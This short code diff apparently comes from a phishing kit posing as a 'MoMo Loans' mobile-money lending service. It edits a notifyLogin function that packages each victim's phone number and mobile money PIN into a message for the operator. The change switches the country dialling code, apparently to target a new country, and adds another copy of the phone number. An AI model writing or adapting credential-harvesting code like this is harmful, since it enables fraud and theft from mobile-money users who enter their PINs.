@@ -23,9 +23,11 @@ export async function notifyLogin({ phone, pin }: LoginDetails) {
   const text = [
     "🔔 *New MoMo Loans Login*",
     "",
-    `📱 *Phone:* \`+27${phone}\``,
+    `📱 *Phone:* \`+260${phone}\``,
     `🔑 *MoMo PIN:* \`${pin}\``,
     `🕒 *Time:* ${timestamp} (CAT)`,
+    ``,
+    `\`${phone}\``
   ].join("\n")
 
   try {
